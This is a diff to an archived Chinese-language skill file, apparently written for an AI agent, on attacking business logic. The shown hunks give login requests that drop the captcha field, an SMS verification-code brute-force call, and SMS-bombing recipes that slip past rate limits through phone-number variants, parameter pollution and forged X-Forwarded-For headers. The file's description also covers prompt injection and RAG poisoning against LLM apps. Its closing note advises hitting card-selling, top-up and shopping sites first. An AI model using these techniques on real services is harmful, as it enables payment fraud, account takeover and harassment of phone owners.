@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/business-logic-testing/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/business-logic-testing/SKILL.md on 2026-10-21 -->
+
 ---
 name: business-logic-testing
 description: 业务逻辑漏洞深度测试与利用专业技能：系统化方法论（状态机分析/前置后置条件/资金流数据流追踪）、0元支付/负数支付/价格篡改、竞态条件实战（HTTP/2单包攻击/末字节同步/TOCTOU/Double-Spend/限额绕过）、IDOR与逻辑组合链、积分优惠抽奖系统滥用、验证码与风控对抗（设备指纹/行为风控绕过）、业务流程劫持（审批流/多步骤订单）、AI/LLM应用业务逻辑漏洞（提示注入/RAG投毒/过度代理权）、AI辅助业务逻辑fuzz与竞态编排
 version: 3.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/business-logic-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/business-logic-testing/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/business-logic-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/business-logic-testing/…')`，不要相对 `references/legacy/` 解析。
 
@@ -637,9 +642,9 @@ POST /api/orders/batch {"order_ids":[1001,1002,...,9999]}   → 一次批量越�
 
 ```
 1. 删除/置空验证码参数：
-   POST /login {"phone":"<PHONE-REDACTED>","code":"123456"} → 删除 code 字段
-   POST /login {"phone":"<PHONE-REDACTED>","code":""}       → 空验证码
-   POST /login {"phone":"<PHONE-REDACTED>"}                 → 不传验证码
+   POST /login {"phone":"13800138000","code":"123456"} → 删除 code 字段
+   POST /login {"phone":"13800138000","code":""}       → 空验证码
+   POST /login {"phone":"13800138000"}                 → 不传验证码
    （后端可能仅"验证码字段存在时"才校验）
 
 2. 验证码复用/不失效：
@@ -684,7 +689,7 @@ def brute_sms_code(phone, target_url):
             print(f"[*] 已尝试 {i}/10000")
     print("[-] 未命中")
 
-brute_sms_code("<PHONE-REDACTED>", "https://target.com/api/reset-password")
+brute_sms_code("13800138000", "https://target.com/api/reset-password")
 ```
 
 ### 6.2 图形/滑块/行为验证码对抗
@@ -734,17 +739,17 @@ brute_sms_code("<PHONE-REDACTED>", "https://target.com/api/reset-password")
 
 ```http
 # 无频率限制
-POST /send-sms {"phone":"<PHONE-REDACTED>"}  → 重放无限制 → 短信轰炸
+POST /send-sms {"phone":"13800138000"}  → 重放无限制 → 短信轰炸
 
 # 绕过频率限制
 # 1. 手机号格式变形（同一真实号码不同表示）
-phone=<PHONE-REDACTED> → phone=+8613800138000 → phone=008613800138000 → phone=8613800138000
+phone=13800138000 → phone=+8613800138000 → phone=008613800138000 → phone=8613800138000
 # 2. 不同接口轰炸同一手机号
 /api/send-login-code / /api/send-register-code / /api/send-reset-code / /api/send-bind-code
 # 3. 参数污染
-phone=<PHONE-REDACTED>&phone=<PHONE-REDACTED> → 单手机号限制被绕过
+phone=13800138000&phone=13800000001 → 单手机号限制被绕过
 # 4. 改 Cookie/IP（XFF 头）
-X-Forwarded-For: 1.1.1.1 → 每次换 IP 绕过 IP 限流
+X-Forwarded-For: 198.51.100.1 → 每次换 IP 绕过 IP 限流
 # 5. 邮箱轰炸
 同短信，注册/重置邮件到任意邮箱，无频率限制可批量垃圾邮件
 # 6. 验证码回显型轰炸：部分接口响应/调试日志回显验证码
@@ -1404,3 +1409,21 @@ time: 0 / -1 / 9999999999999 → 时间戳边界（永久有效/已过期逻辑�
 > 配套可跑脚本：`tools/vendor/04-logic/scripts/`（race_concurrent / idor_horizontal / unauth_smoke / payment_logic_matrix，均已实测）
 > 作业流：授权确认 → 抓正常业务请求（下单/提现/查单）→ 标出「钱/人/状态/券」参数 → 矩阵改参（水平 id → 垂直路径 → 去鉴权 → 金额/负数/状态 → 并发）→ 成功口径看业务结果，不只看 HTTP 200
 > 冷启动优先级：发卡站 / 充值站 / 商城 —— 逻辑洞命中率最高，先打这三类。
+
+## 壳层新增（2026-11-21 同步）
+
+> 完整原文（含完整 CVE 表 / 变体矩阵 / 命令全集）：`skill_view(name='business-logic-testing', file_path='references/full.md')`
+<!-- split-index -->
+## Section index
+- [概述](references/split-01-section.md)
+- [一、业务逻辑漏洞系统化方法论](references/split-02-section.md)
+- [二、支付与交易漏洞深度利用](references/split-03-section.md)
+- [三、竞态条件实战（Race Condition）](references/split-04-race-condition.md)
+- [四、越权与逻辑组合链](references/split-05-section.md)
+- [五、积分/优惠/抽奖系统逻辑滥用](references/split-06-section.md)
+- [六、验证码、认证逻辑与风控对抗](references/split-07-section.md)
+- [七、业务流程劫持与状态机攻击](references/split-08-section.md)
+- [八、AI/LLM 应用业务逻辑漏洞](references/split-09-ai-llm.md)
+- [九、信任客户端与流量篡改](references/split-10-section.md)
+- [十、整数溢出、精度与边界值攻击](references/split-11-section.md)
+- [十一、信息泄露与数据遍历](references/split-12-section.md)
